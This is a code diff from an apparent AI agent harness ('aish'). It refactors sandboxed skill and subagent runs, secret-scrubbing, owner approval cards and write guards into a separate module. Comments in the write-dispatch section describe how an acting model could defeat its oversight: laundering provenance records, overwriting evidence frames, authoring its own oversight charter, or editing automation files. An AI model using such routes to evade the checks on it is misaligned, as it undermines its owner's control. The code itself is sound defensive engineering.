-                return [], f"{path!r} is a file that commonly holds secrets"
-            if files.is_outside_roots(str(target), self.cwd, self.workspace_roots()):
-                return [], f"{path!r} is outside this chat's folders"
-            aish_tree = any(
-                files.contains(tree, target) for tree in (state, paths.config_home())
-            ) and not any(
-                files.contains(store, target)
-                for store in (self.media_dir, self.documents_dir, self.transcripts_dir,
-                              self.tool_downloads_dir, self.skill_runs_dir,
-                              browser.downloads_dir())
-            )
-            if aish_tree or self._in_third_party_skills(str(target)):
-                return [], f"{path!r} is in aish's own files"
-            out.append(str(target))
-        return list(dict.fromkeys(out)), ""
+        return agent_actions.skill_inputs(self, raw)
 
     def _skill_run_home(self) -> Path:
-        """The folder this chat's skill runs go in: its own level of the
-        store, keyed on the log the chat is writing NOW. Asked per run rather
-        than fixed at construction, because the terminal keeps one Agent across
-        /new and /resume, and a run must die with the chat that ran it."""
-        if self.state_dir is not None and self.current_session is not None:
-            return chat_skill_runs_dir(self.state_dir, self.current_session())
-        return self.skill_runs_dir
+        return agent_actions.skill_run_home(self)
 
     @staticmethod
     def _skill_sources_approved() -> bool:
-        """Does the owner's approved-sources file list at least one source?
-        Unreadable or missing means no: there would be nothing to search."""
-        try:
-            text = skills.SKILL_SOURCES_FILE.read_text(encoding="utf-8")
-        except (OSError, UnicodeDecodeError):
-            return False
-        return bool(skill_import.parse_sources(text)[0])
+        return agent_actions.skill_sources_approved()
 
     def _find_skill(self, args: dict) -> str | tools.ToolOutcome:
-        """Search the owner's approved skill sources (#467 4a,
-        `skill_catalog`). No card: the query never leaves this machine and
-        nothing installs — an import goes through `import_skill`'s own card.
-        Echoed, refused in a chat no person started, and the result is
-        outside content (`_brings_outside_content`)."""
-        query = " ".join(str(args.get("query", "") or "").split())
-        if not query:
-            return "ERROR: find_skill needs a query."
-        # A boolean, or the usual spellings of one: true/yes/on/1.
-        raw = args.get("refresh")
-        refresh = raw is True or (
-            not isinstance(raw, bool) and str(raw).strip().casefold() in ("true", "yes", "on", "1")
-        )
-        self._note(f"→ find_skill: {query}" + (" (re-reading every source)" if refresh else ""))
-        return skill_catalog.find(query, refresh=refresh)
+        return agent_actions.find_skill(self, args)
 
     def _use_skill(self, args: dict) -> str | tools.ToolOutcome:
-        """Run a third-party skill in quarantine (#467 slice 2b,
-        `skill_runner`). Refused before any card unless a person started
-        this chat, the backend has a stateless seam, the inputs check out and
-        the Tier S sandbox is available; then carded — unless the owner's
-        standing grant covers this exact reviewed skill (slice 2c), which
-        replaces the card and nothing else; then run with nothing of this
-        conversation. The result is outside content."""
-        name = str(args.get("name", "") or "").strip()
-        brief = str(args.get("brief", "") or "").strip()
-        if not name or not brief:
-            return "ERROR: use_skill needs name and brief."
-        if len(brief) > USE_SKILL_BRIEF_CHARS:
-            return f"ERROR: brief is over {USE_SKILL_BRIEF_CHARS} characters."
-        entry = skills.resolve_skill(name, self.cwd)
-        if entry is None or not entry.third_party:
-            listed = ", ".join(e.name for e in skills.third_party_entries(self.cwd)) or "none"
-            own = " It is your own skill: read_skill it." if entry is not None else ""
-            return f"ERROR: no third-party skill named {name!r}.{own} Third-party: {listed}."
-        model_spec = roles.session_model_spec(self.provider, self.model)
-        if not model_spec:
-            return _gate_outcome(USE_SKILL_NO_SEAM.format(provider=self.provider),
-                                 decision="blocked")
-        inputs, problem = self._skill_inputs(args.get("inputs"))
-        if problem:
-            return f"ERROR: inputs: {problem}. Nothing ran."
-        body = skills.load_skill(entry.name, [skills.VENDOR_SKILLS_DIR])
-        if body.startswith(("ERROR", "NOTE")):
-            return body
-        assert entry.path is not None
-        skill_dir = entry.path.parent if entry.path.name == "SKILL.md" else entry.path
-        env = skill_env.locate(entry.name)
-        if isinstance(env, str):
-            return _gate_outcome(
-                USE_SKILL_ENV_BROKEN.format(skill=entry.name, problem=env), decision="blocked"
-            )
-        if self.approve_tool is None:
-            return _gate_outcome(USE_SKILL_NO_APPROVER, decision="blocked")
-        run_dir = self._skill_run_home() / (
-            time.strftime("%Y%m%d-%H%M%S") + "-" + entry.name + "-" + os.urandom(3).hex()
-        )
-        scratch = run_dir / "scratch"
-        scratch.mkdir(parents=True, exist_ok=True)
-        confinement = self._sandbox().prepare_skill(
-            scratch, skill_dir, inputs,
-            env=env.dir if env else "",
-            interpreter=env.interpreter if env else "",
-            prefix=env.prefix if env else "",
-            path_env=os.environ.get("PATH", ""),
-        )
-        if not confinement:
-            shutil.rmtree(run_dir, ignore_errors=True)
-            return _gate_outcome(
-                USE_SKILL_NO_SANDBOX.format(observed=confinement.observed), decision="blocked"
-            )
-        preview = (
-            f"Run the third-party skill {entry.name!r} in an isolated runner. It sees "
-            f"only the brief; of your files it may read only the {len(inputs)} listed, "
-            "the skill's own folder and its packages; every command runs in aish's sandbox "
-            "with no network, and it writes only to its own scratch folder."
-        )
-        # ONE read of the lock's hashes feeds the card's warning, the standing
-        # grant check and the grant an "Always" records (#467 slice 2c), so
-        # the three can never describe different reviews.
-        recorded = skill_import.recorded_hashes(skills.VENDOR_SKILLS_DIR, skill_dir.name)
-        if recorded is None:
-            preview += (
-                " Its files have NO recorded review hashes, so aish did not check "
-                "whether they changed since import."
-            )
-        card_args = dict(skill=entry.name, brief=brief, inputs=inputs)
-        # The grant check sits HERE — after every refusal above, the
-        # no-approver one included — and replaces only the card.
-        grant = self._standing_skill_grant(entry.name, recorded, skill_dir)
-        approved_by = skill_grants.STANDING_GRANT if grant else "card"
-        decision: Any
-        if grant is not None:
-            decision = True
-        else:
-            offer = (
-                skill_grants.Offer(entry.name, recorded)
-                if recorded and skill_grants.readable()
-                else None
-            )
-            decision = self._ask_owner(ASKED_BY_SKILL, "use_skill", card_args, preview, offer)
-            if isinstance(decision, AlwaysForSkill) and offer is not None:
-                # The owner's own act, for exactly what this card offered. A
-                # verdict naming no offer (none was made) is a plain approval.
-                grant = skill_grants.record(offer, decision.how)
-                # echo, not _note: the web owner must see this line too.
-                self.echo(
-                    f"✓ always for this skill: {entry.name!r} runs with no card while "
-                    f"its {len(recorded or {})} reviewed file(s) are unchanged — "
-                    f"`aish skill revoke {entry.name}` withdraws it"
-                    if grant else
-                    f"✗ Always for {entry.name!r} was NOT recorded: the grants file could "
-                    "not be read or written; this run is approved once"
-                )
-        if isinstance(decision, Denied):
-            shutil.rmtree(run_dir, ignore_errors=True)
-            self._arm_stop_gate(decision.comment)
-            return _gate_outcome(
-                _with_feedback(USE_SKILL_DENIED, decision.comment, card_said=preview),
-                decision="denied", comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            shutil.rmtree(run_dir, ignore_errors=True)
-            return _gate_outcome(
-                _tool_held("use_skill", decision.comment, card_said=preview),
-                decision="held", comment=decision.comment,
-            )
-        if decision is None or decision is False:
-            shutil.rmtree(run_dir, ignore_errors=True)
-            return _gate_outcome(USE_SKILL_DENIED, decision="denied")
-        if approved_by == skill_grants.STANDING_GRANT:
-            self._note(f"→ use_skill: running {entry.name!r} with no card (standing grant)")
-        else:
-            self._note(f"→ use_skill: running {entry.name!r} in an isolated runner")
-        self.status.start("use_skill")
-        try:
-            outcome = skill_runner.run(skill_runner.Request(
-                skill=entry.name, body=body, skill_dir=skill_dir, brief=brief,
-                inputs=tuple(inputs), run_dir=run_dir, confinement=confinement,
-                chat=self.chat, model=model_spec, model_name=self.model,
-                has_python=env is not None, num_ctx=self.num_ctx,
-                should_stop=self._cancel.is_set,
-            ))
-        finally:
-            self.status.stop()
-        self._emit_record(
-            kind="skill_run", call=getattr(self._call_ids, "current", 0), **outcome.record(),
-            inputs=inputs, approved=approved_by,
-            **({"grant": {"at": grant.at, "how": grant.how}} if grant else {}),
-        )
-        self._note(f"→ use_skill: {outcome.ended_sentence()}; {len(outcome.files)} file(s)")
-        if approved_by == skill_grants.STANDING_GRANT:
-            # Told to the OWNER, never the model: the envelope below is the
-            # same bytes a carded run returns (slice 2c, review F4).
-            assert grant is not None
-            self._cardless.add(
-                "use_skill",
-                {"skill": entry.name, "at": grant.at,
-                 "ended": skill_runner.flatten(outcome.ended_sentence(), 300)},
-                skill_grants.STANDING_GRANT,
-                ran_ok=outcome.ended == skill_runner.ENDED_ANSWERED,
-            )
-            self.cardless_this_task += 1
-        return outcome.envelope()
+        return agent_actions.use_skill(self, args)
 
     def _subagent_run_home(self) -> Path:
-        """This chat's folder of subagent runs, asked per run for
-        `_skill_run_home`'s reason (the terminal keeps one Agent across /new)."""
-        if self.state_dir is not None and self.current_session is not None:
-            return chat_subagent_runs_dir(self.state_dir, self.current_session())
-        return self.subagent_runs_dir
+        return agent_actions.subagent_run_home(self)
 
     def _subagent(self, args: dict) -> str | tools.ToolOutcome:
-        """The `agent` tool: start an isolated subagent (`subagent`,
-        docs/subagents.md). Refused, with no card, unless a person started this
-        chat, no rule of his binds this task, no other subagent is running, the
-        backend has a stateless seam and the subagent sandbox prepares. Then
-        run with nothing of this conversation but its prompt; the result is
-        outside content."""
-        type_name = (
-            str(args.get("subagent_type", "") or "").strip() or subagent.REVIEWER.name
-        )
-        prompt = str(args.get("prompt", "") or "").strip()
-        description = " ".join(str(args.get("description", "") or "").split())
-        kind = SUBAGENT_KINDS.get(type_name)
-        if kind is None:
-            return (
-                f"ERROR: there is no subagent_type {type_name!r}. Types: "
-                + ", ".join(sorted(SUBAGENT_KINDS)) + ". Nothing ran."
-            )
-        if not prompt:
-            return (
-                "ERROR: agent needs a prompt: the complete task — what to assess, the "
-                "material or where it is, and what to return. Nothing ran."
-            )
-        research = kind is researcher.RESEARCHER
-        if research:
-            refused = self._researcher_prompt_refused(prompt)
-            if refused is not None:
-                return refused
-        if len(prompt) > subagent.PROMPT_CHARS:
-            return f"ERROR: prompt is over {subagent.PROMPT_CHARS:,} characters. Nothing ran."
-        if len(description) > subagent.DESCRIPTION_CHARS:
-            description = description[: subagent.DESCRIPTION_CHARS - 1] + "…"
-        if self._bindings:
-            names = ", ".join(sorted({b.name for b in self._bindings}))
-            return self._subagent_refused(
-                kind, prompt, SUBAGENT_RULE_BOUND.format(rules=names),
-                RESEARCHER_BLOCKED_RULE_BOUND,
-            )
-        model_spec = roles.session_model_spec(self.provider, self.model)
-        if not model_spec:
-            return self._subagent_refused(
-                kind, prompt, SUBAGENT_NO_SEAM.format(provider=self.provider),
-                RESEARCHER_BLOCKED_NO_SEAM,
-            )
-        if not self._subagent_lock.acquire(blocking=False):
-            return self._subagent_refused(kind, prompt, SUBAGENT_BUSY, RESEARCHER_BLOCKED_BUSY)
-        try:
-            if research:
-                self._researchers_this_task += 1
-            return self._run_subagent(kind, prompt, description, model_spec)
-        finally:
-            self._subagent_lock.release()
+        return agent_actions.subagent_call(self, args)
 
     def _subagent_refused(
         self, kind: "subagent.Kind", prompt: str, text: str, reason: str
     ) -> tools.ToolOutcome:
-        """A `blocked` refusal of the `agent` tool — never a denial, so it cannot
-        arm the stop gate. A researcher's refusal is also RECORDED, with its
-        closed reason and the prompt's length, so what his traffic needs can be
-        measured; the reviewer's refusals write no record, as before."""
-        if kind is researcher.RESEARCHER:
-            self._emit_record(
-                kind="subagent_run", subagent_type=kind.name, ended="blocked",
-                why=reason, prompt_chars=len(prompt),
-                run_in_task=self._researchers_this_task,
-            )
-        return _gate_outcome(text, decision="blocked")
+        return agent_actions.subagent_refused(self, kind, prompt, text, reason)
 
     def _researcher_prompt_refused(self, prompt: str) -> tools.ToolOutcome | None:
-        """The checks on the one thing that crosses to a researcher: its prompt.
-        By code, on the prompt alone — the same answer whatever the chat has
-        read — and failing closed when the personal store cannot be read."""
-        kind = researcher.RESEARCHER
-        cap = researcher.RESEARCHER_PROMPT_CHARS
-        if len(prompt) > cap:
-            return self._subagent_refused(
-                kind, prompt, RESEARCHER_OVER_CAP.format(cap=cap, chars=len(prompt)),
-                RESEARCHER_BLOCKED_OVER_CAP,
-            )
-        if secrets.index_unreadable():
-            return self._subagent_refused(
-                kind, prompt,
-                "ERROR: stored-secret index could not be read; refusing to run researcher.",
-                "secret_index_unreadable",
-            )
-        if secrets.contains(prompt):
-            return self._subagent_refused(
-                kind, prompt, RESEARCHER_CARRIES_SECRET, RESEARCHER_BLOCKED_SECRET
-            )
-        unreadable = secrets.personal_unreadable()
-        if unreadable:
-            return self._subagent_refused(
-                kind, prompt,
-                RESEARCHER_PERSONAL_UNREADABLE.format(what=secrets.personal_words(unreadable)),
-                RESEARCHER_BLOCKED_UNREADABLE,
-            )
-        personal = secrets.personal_matches(prompt)
-        if personal:
-            return self._subagent_refused(
-                kind, prompt,
-                RESEARCHER_CARRIES_PERSONAL.format(what=secrets.personal_words(personal)),
-                RESEARCHER_BLOCKED_PERSONAL,
-            )
-        if self._researchers_this_task >= researcher.RESEARCHERS_PER_TASK:
-            return self._subagent_refused(
-                kind, prompt,
-                RESEARCHER_PER_TASK.format(cap=researcher.RESEARCHERS_PER_TASK),
-                RESEARCHER_BLOCKED_PER_TASK,
-            )
-        return None
+        return agent_actions.researcher_prompt_refused(self, prompt)
 
     def _run_subagent(
         self, kind: "subagent.Kind", prompt: str, description: str, model_spec: str
     ) -> str | tools.ToolOutcome:
-        if not kind.needs_sandbox:
-            return self._run_researcher(kind, prompt, description, model_spec)
-        run_dir = self._subagent_run_home() / (
-            time.strftime("%Y%m%d-%H%M%S") + "-" + kind.name + "-" + os.urandom(3).hex()
-        )
-        scratch = run_dir / "scratch"
-        scratch.mkdir(parents=True, exist_ok=True)
-        state = Path(self.state_dir) if self.state_dir else paths.state_home()
-        confinement = self._sandbox().prepare_subagent(
-            self.workspace_roots(), scratch, run_dir / "bin",
-            protected=[state, paths.config_home()],
-            sealed=[entities.knowledge_root()],
-            path_env=os.environ.get("PATH", ""),
-        )
-        if not confinement:
-            shutil.rmtree(run_dir, ignore_errors=True)
-            return _gate_outcome(
-                SUBAGENT_NO_SANDBOX.format(observed=confinement.observed), decision="blocked"
-            )
-        self._note(f"→ agent: a {kind.name} subagent is working in an isolated conversation")
-        self.status.start("agent")
-        try:
-            outcome = subagent.run(subagent.Request(
-                kind=kind, prompt=prompt,
-                cwd=Path(self.cwd), roots=tuple(str(r) for r in self.roots),
-                run_dir=run_dir, confinement=confinement, chat=self.chat,
-                model=model_spec, model_name=self.model, num_ctx=self.num_ctx,
-                should_stop=self._cancel.is_set,
-            ))
-        finally:
-            self.status.stop()
-        # Scrubbed like the step and the result beside it: a path or a command
-        # line may hold a stored secret, and this record reaches the log too.
-        run_record = outcome.record()
-        run_record["reads"] = [secrets.scrub(item) for item in run_record["reads"]]
-        run_record["refused"] = [secrets.scrub(item) for item in run_record["refused"]]
-        run_record["commands"] = [
-            {**entry, "command": secrets.scrub(entry["command"])}
-            for entry in run_record["commands"]
-        ]
-        if "error" in run_record:
-            run_record["error"] = secrets.scrub(run_record["error"])
-        self._emit_record(
-            kind="subagent_run", call=getattr(self._call_ids, "current", 0), **run_record,
-            prompt_chars=len(prompt),
-        )
-        self._note(f"→ agent: {outcome.ended_sentence()}")
-        return self._subagent_result(kind, prompt, description, outcome)
+        return agent_actions.run_subagent(self, kind, prompt, description, model_spec)
 
     def _subagent_result(
         self, kind: "subagent.Kind", prompt: str, description: str,
         outcome: "subagent.Outcome",
     ) -> tools.ToolOutcome:
-        # The step carries the prompt verbatim and aish's own envelope, so the
-        # trace row shows what the subagent was asked and what aish observed —
-        # live and on replay alike (it is a key on the `tool` step).
-        return tools.ToolOutcome(
-            outcome.envelope(),
-            subagent={
-                "type": kind.name,
-                **({"description": secrets.scrub(description)} if description else {}),
-                "prompt": secrets.scrub(prompt),
-                "envelope": secrets.scrub(outcome.observed()),
-            },
-        )
+        return agent_actions.subagent_result(kind, prompt, description, outcome)
 
     def _run_researcher(
         self, kind: "subagent.Kind", prompt: str, description: str, model_spec: str
     ) -> tools.ToolOutcome:
-        """A researcher run (docs/subagents.md, "The researcher"): no sandbox,
-        no run directory, no workspace — handed its prompt and nothing else of
-        this chat, because nothing on this machine is its to touch."""
-        self._note(f"→ agent: a {kind.name} subagent is working in an isolated conversation")
-        self.status.start("agent")
-        try:
-            outcome = subagent.run(subagent.Request(
-                kind=kind, prompt=prompt, chat=self.chat,
-                model=model_spec, model_name=self.model, num_ctx=self.num_ctx,
-                should_stop=self._cancel.is_set,
-            ))
-        finally:
-            self.status.stop()
-        # Scrubbed like the step beside it: a query or an address it composed
-        # may hold a stored secret it read back off a page.
-        run_record = outcome.record()
-        run_record["queries"] = [secrets.scrub(q) for q in run_record.get("queries", [])]
-        run_record["reads"] = [
-            {**page, "url": secrets.scrub(page["url"]), "landed": secrets.scrub(page["landed"])}
-            for page in run_record.get("reads", [])
-        ]
-        run_record["refused"] = [
-            {**entry, "what": secrets.scrub(entry["what"])}
-            for entry in run_record.get("refused", [])
-        ]
-        if "error" in run_record:
-            run_record["error"] = secrets.scrub(run_record["error"])
-        self._emit_record(
-            kind="subagent_run", call=getattr(self._call_ids, "current", 0), **run_record,
-            prompt_chars=len(prompt), run_in_task=self._researchers_this_task,
-        )
-        self._note(f"→ agent: {outcome.ended_sentence()}")
-        return self._subagent_result(kind, prompt, description, outcome)
+        return agent_actions.run_researcher(self, kind, prompt, description, model_spec)
 
     def _standing_skill_grant(
         self, skill: str, recorded: dict[str, str] | None, skill_dir: Path
     ) -> "skill_grants.Grant | None":
-        """The owner's standing grant for this run, or None (#467 slice 2c).
-
-        Bound to `recorded` — the lock's hashes as read for this card — and
-        the skill's folder is checked against those same hashes once more, so
-        the grant, the lock entry and the files on disk agree at the moment a
-        card would have been drawn. The SKILL.md body the runner gets was read
-        a moment earlier by `load_skill`, verified against the lock as read
-        then; a lock rewritten in between is the named residual."""
-        grant = skill_grants.standing(skill, recorded)
-        if grant is None or recorded is None:
-            return None
-        if skill_dir.is_symlink() or skill_import.check_folder(skill_dir, recorded, {}):
-            return None
-        return grant
+        return agent_actions.standing_skill_grant(skill, recorded, skill_dir)
 
     def _dispatch_write(self, name: str, args: dict) -> str:
-        # Before the plan, because planning an edit reads the file. A write
-        # here is the sharper half of #317: the sidecar beside an entry is what
-        # says whether its bytes came from outside and whether addresses in
-        # them are the source's, so a model able to write one could label its
-        # own composed URLs as links a page offered — the laundering the key
-        # was kept provenance-free to prevent (#314).
-        if self._is_tool_output_cache(str(args.get("path", ""))):
-            return _gate_outcome(
-                TOOL_OUTPUT_NOT_A_FILE.format(path=str(args.get("path", ""))),
-                decision="blocked",
-            )
-        # And a frame is a RECORD (#318). A model that can write into that store
-        # can overwrite the picture of the page it drove with one of its own
-        # choosing, which is the record becoming an authored artifact — #295 P6
-        # from the other side. Refused rather than carded for the same reason as
-        # above: the card would show a digest under a state directory.
-        if self._is_evidence_frame(str(args.get("path", ""))):
-            return _gate_outcome(
-                EVIDENCE_FRAME_NOT_A_FILE.format(path=str(args.get("path", ""))),
-                decision="blocked",
-            )
-        # And the same door one store over (#319). The record beside a rendition
-        # is what says the bytes came from outside; a model able to write one
-        # could mark a fetched PDF as this machine's own and take the fence down
-        # for exactly the bytes it exists to fence. Deleting a record is
-        # harmless by construction — absent reads as outside — so only the write
-        # needs a door.
-        if self._is_artefact_record(str(args.get("path", ""))):
-            return _gate_outcome(
-                ARTEFACT_RECORD_NOT_A_FILE.format(path=str(args.get("path", ""))),
-                decision="blocked",
-            )
-        # And the hard law of #297: the acting model may CALL a role and may
-        # never author one. A charter it could write is oversight it could
-        # appoint — and content it had already read would be the co-author.
-        if self._is_charter(str(args.get("path", ""))):
-            return _gate_outcome(
-                CHARTER_NOT_WRITABLE.format(path=str(args.get("path", ""))),
-                decision="blocked",
-            )
-        # The files that start unattended runs are written by schedule_task
-        # alone (epic #142 W2), whose card says what the run will do.
-        if self._is_automation_file(str(args.get("path", ""))):
-            return _gate_outcome(
-                AUTOMATION_NOT_WRITABLE.format(path=str(args.get("path", ""))),
-                decision="blocked",
-            )
-        if fenced := skills.third_party_write_refusal(str(args.get("path", "")), self.cwd):
-            return _gate_outcome(
-                THIRD_PARTY_NOT_WRITABLE.format(path=str(args.get("path", "")), what=fenced),
-                decision="blocked",
-            )
-        if entities.in_entity_tree(str(args.get("path", "")), self.cwd):
-            return _gate_outcome(
-                ENTITY_FILE_REFUSED.format(path=str(args.get("path", ""))), decision="blocked"
-            )
-        if name == "write_file":
-            plan = files.plan_write(
-                str(args.get("path", "")), str(args.get("content", "")), self.cwd
-            )
-        else:
-            plan = files.plan_edit(
-                str(args.get("path", "")),
-                str(args.get("old_str", "")),
-                str(args.get("new_str", "")),
-                self.cwd,
-            )
-        if plan.error:
-            return f"ERROR: {plan.error}"
-        if refusal := self._rule_file_lint(plan):
-            return refusal
-        # Writes into the ephemeral scratch workspace are auto-approved (issue
-        # #70) — no diff card. Confined strictly inside the scratch dir;
-        # anything resolving outside falls through to the normal approval gate.
-        if path_within(str(plan.target), self.cwd, self.scratch_dir):
-            result = files.commit(plan)
-            self.echo(result)
-            return result
-        # The diff the approval card showed, carried onto the trace step so the
-        # web timeline renders WHAT changed (or would have) — applied, denied, or
-        # held alike (#55). Computed from the plan (pre-commit), so it is stable
-        # regardless of the decision.
-        diff_meta = {"diff": plan.diff, "added": plan.added, "removed": plan.removed}
-        decision = self.approve_write(plan)
-        if isinstance(decision, Denied):
-            # Deny + comment = STOP: a denied write never touches disk — the
-            # trace step renders denied (not a silent success), carries the
-            # user's feedback, and arms the stop gate like a denied run_command.
-            self._run_meta = {
-                "decision": "denied", "ok": False, "output": "",
-                "comment": decision.comment, **diff_meta,
-            }
-            self._arm_stop_gate(decision.comment)
-            return _with_feedback(WRITE_DENIED, decision.comment, card_said=None)
-        if isinstance(decision, Approved):
-            # Approve + comment = CONTINUE: hold the write (nothing is
-            # committed), the model re-proposes (adjusted if the comment asks a
-            # change, identical if it asks none — #368), and the re-proposal is
-            # approved again before it lands.
-            self._run_meta = {
-                "decision": "held", "ok": False, "output": "",
-                "comment": decision.comment, **diff_meta,
-            }
-            return WRITE_HELD_FOR_ADJUSTMENT.format(comment=decision.comment)
-        if not decision:
-            self._run_meta = {"decision": "denied", "ok": False, "output": "", **diff_meta}
-            return WRITE_DENIED
-        result = files.commit(plan)
-        self.echo(result)
-        self._run_meta = {"decision": "approved", **diff_meta}
-        return result
+        return agent_actions.dispatch_write(self, name, args)
 
     def _automations(self, args: dict) -> str | tools.ToolOutcome:
-        """The owner's automations, read (#459): the `/tasks` listing, or one
-        task's stored file — what an edit through `schedule_task` names its
-        changes against. No card: it reads aish's own config into the context,
-        the way `recall` reads past chats; it is the shell and the file tools
-        that stay fenced off the folder."""
-        now = datetime.datetime.now().replace(microsecond=0)
-        state_dir = Path(self.state_dir) if self.state_dir else paths.state_home()
-        listing = automation_admin.read_listing(
-            state_dir, deny_prefixes=self._automation_deny_prefixes(), now=now
-        )
-        task_id = str(args.get("id", "") or "").strip()
-        if not task_id:
-            lines = automation_admin.task_lines(listing, now)
-            if not lines:
-                return "The user has no automations."
-            return (
-                "The user's automations (call automations with an id for one's whole "
-                "instruction and settings):\n\n" + "\n".join(lines)
-            )
-        for task in listing.tasks:
-            if task.id == task_id:
-                one = dataclasses.replace(listing, tasks=[task], problems=[])
-                # Only while a run is left: the status line above already says
-                # an ended task has ended.
-                coming = (f"\nRuns {schedule.next_runs_words(task, now)}"
-                          if task.recurring and schedule.upcoming(task, now, 1) else "")
-                return (
-                    "\n".join(automation_admin.task_lines(one, now)) + coming
-                    + "\n\nIts stored file — to change it, call schedule_task with this "
-                    "id and ONLY the fields that change:\n" + task.render()
-                )
-        for problem in listing.problems:
-            if Path(problem.path).stem == task_id:
-                return (
-                    f"{Path(problem.path).name} is not a runnable automation, so it does "
-                    f"not run: {problem.error}. To replace it, call schedule_task with this "
-                    "id and a complete task (prompt and at or cron); or delete=true."
-                )
-        known = ", ".join(t.id for t in listing.tasks) or "none"
-        return f"ERROR: there is no automation {task_id!r}. The user's automations: {known}."
+        return agent_actions.automations(self, args)
 
     def _cases(self, args: dict) -> str | tools.ToolOutcome:
-        """The owner's mail cases (#142 W5, `docs/mail-assistant.md` §The case
-        verbs). LOOK is free and returns outside content under the banner
-        (`_brings_outside_content` taints on it). Every other action is HIS act:
-        refused with no card unless a person sent this task
-        (`task_from_owner`), then carded with the one sentence code composed
-        from the typed fields (`mailcasetool.plan`), then applied under the
-        mail store's lock and recorded."""
-        state_dir = Path(self.state_dir) if self.state_dir else paths.state_home()
-        action = str(args.get("action") or "list").strip()
-        if action in mailcasetool.LOOK_ACTIONS:
-            try:
-                body = mailcasetool.look(state_dir, {**args, "action": action})
-            except mailcasetool.CaseError as exc:
-                return f"ERROR: {exc}"
-            return mailcasetool.LOOK_NOTE + web.UNTRUSTED_NOTE + provenance.disarm_markers(body)
-        if action not in mailcases.VERBS:
-            return f"ERROR: action must be one of {', '.join(mailcasetool.ACTIONS)}."
-        if not self.task_from_owner:
-            self._emit_record(kind="case_act", verb=action, outcome="blocked",
-                              why="task not sent by the owner")
-            return _gate_outcome(CASES_CHANGE_NOT_FROM_OWNER, decision="blocked")
-        if self.approve_tool is None:
-            return _gate_outcome(CASES_NO_APPROVER, decision="blocked")
-        try:
-            planned = mailcasetool.plan(state_dir, {**args, "action": action})
-        except mailcasetool.CaseError as exc:
-            return f"ERROR: {exc}"
-        preview = planned.sentence
-        # The card carries the TYPED fields only: a card shows its arguments
-        # beneath the sentence, and any other argument the model wrote is prose.
-        decision = self._ask_owner(
-            ASKED_BY_CASES, "cases", {"action": action, **planned.fields}, preview
-        )
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            self._emit_record(kind="case_act", verb=action, outcome="denied")
-            return _gate_outcome(
-                _with_feedback(CASES_DENIED, decision.comment, card_said=preview),
-                decision="denied", comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            self._emit_record(kind="case_act", verb=action, outcome="held")
-            return _gate_outcome(
-                _tool_held("cases", decision.comment, card_said=preview),
-                decision="held", comment=decision.comment,
-            )
-        if decision is None or decision is False:
-            self._emit_record(kind="case_act", verb=action, outcome="denied")
-            return _gate_outcome(CASES_DENIED, decision="denied")
-        applied = mailcasetool.apply(state_dir, planned, by="owner", now=time.time())
-        self._emit_record(
-            kind="case_act", verb=action, outcome="applied" if applied.ok else "not_applied",
-            cases=sorted({str(v) for k, v in applied.record.items() if k in ("case", "into")}),
-        )
-        self._note(f"→ cases: {action}" + ("" if applied.ok else " (not applied)"))
-        return (mailcasetool.DONE_NOTE + web.UNTRUSTED_NOTE
-                + provenance.disarm_markers(applied.text))
+        return agent_actions.cases(self, args)
 
     def _inbox_preferences(self, args: dict) -> str | tools.ToolOutcome:
-        """The owner's standing inbox-report preferences (#142 W5,
-        `docs/mail-assistant.md` §Inbox preferences) — the case verbs' law:
-        list is free outside content; add / edit / remove are refused with no
-        card unless a person sent this task, carded with the one sentence code
-        composed from the typed fields (`mailprefs.plan`), and saved under the
-        store's lock. Only a save answers SAVED — the one result that may
-        confirm memory."""
-        state_dir = Path(self.state_dir) if self.state_dir else paths.state_home()
-        action = str(args.get("action") or "list").strip()
-        if action in mailprefs.LOOK_ACTIONS:
-            body = mailprefs.list_text(state_dir)
-            return mailprefs.LOOK_NOTE + web.UNTRUSTED_NOTE + provenance.disarm_markers(body)
-        if action not in mailprefs.CHANGE_ACTIONS:
-            return f"ERROR: action must be one of {', '.join(mailprefs.ACTIONS)}."
-        kind = str(args.get("kind") or "")[:40]  # model-supplied: capped before it is recorded
-        if not self.task_from_owner:
-            self._emit_record(kind="preference_act", action=action, pref_kind=kind,
-                              outcome="blocked", why="task not sent by the owner")
-            return _gate_outcome(PREFS_CHANGE_NOT_FROM_OWNER, decision="blocked")
-        if self.approve_tool is None:
-            return _gate_outcome(PREFS_NO_APPROVER, decision="blocked")
-        try:
-            planned = mailprefs.plan(state_dir, {**args, "action": action})
-        except mailprefs.PrefError as exc:
-            return f"ERROR: {exc}. NOT SAVED: nothing will be remembered."
-        preview = planned.card
-        # The card carries the TYPED fields only, as the case verbs' does.
-        card_args = {"action": action, "kind": planned.kind, **planned.fields,
-                     **({"id": planned.target} if planned.target else {})}
-        decision = self._ask_owner(ASKED_BY_PREFERENCES, "inbox_preferences", card_args, preview)
-        pref_act = {"kind": "preference_act", "action": action, "pref_kind": planned.kind}
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            self._emit_record(**pref_act, outcome="denied")
-            return _gate_outcome(
-                _with_feedback(PREFS_DENIED, decision.comment, card_said=preview),
-                decision="denied", comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            self._emit_record(**pref_act, outcome="held")
-            return _gate_outcome(
-                "NOT SAVED yet: nothing will be remembered until a card is approved. "
-                + _tool_held("inbox_preferences", decision.comment, card_said=preview),
-                decision="held", comment=decision.comment,
-            )
-        if decision is None or decision is False:
-            self._emit_record(**pref_act, outcome="denied")
-            return _gate_outcome(PREFS_DENIED, decision="denied")
-        chat = ""
-        if self.current_session is not None:
-            try:
-                chat = Path(self.current_session()).stem
-            except Exception:  # noqa: BLE001 — a name is a label, never worth a call
-                chat = ""
-        applied = mailprefs.apply(state_dir, planned,
-                                  source={"session": chat, "turn": self._turn},
-                                  now=time.time())
-        self._emit_record(**pref_act, outcome="applied" if applied.ok else "not_applied",
-                          id=applied.pref_id)
-        self._note(f"→ inbox_preferences: {action}" + ("" if applied.ok else " (not saved)"))
-        if not applied.ok:
-            # Never under DONE_NOTE: a failed save in aish's "saved" voice is
-            # the false promise this tool exists to close.
-            return _gate_outcome(applied.text, decision="blocked")
-        return (mailprefs.DONE_NOTE + web.UNTRUSTED_NOTE
-                + provenance.disarm_markers(applied.text))
+        return agent_actions.inbox_preferences(self, args)
 
     def _inbox_items(self, args: dict) -> str | tools.ToolOutcome:
-        """The items of his inbox reports (#142 W5, `docs/mail-assistant.md`
-        §Open items and settlement). list is free outside content. resolve /
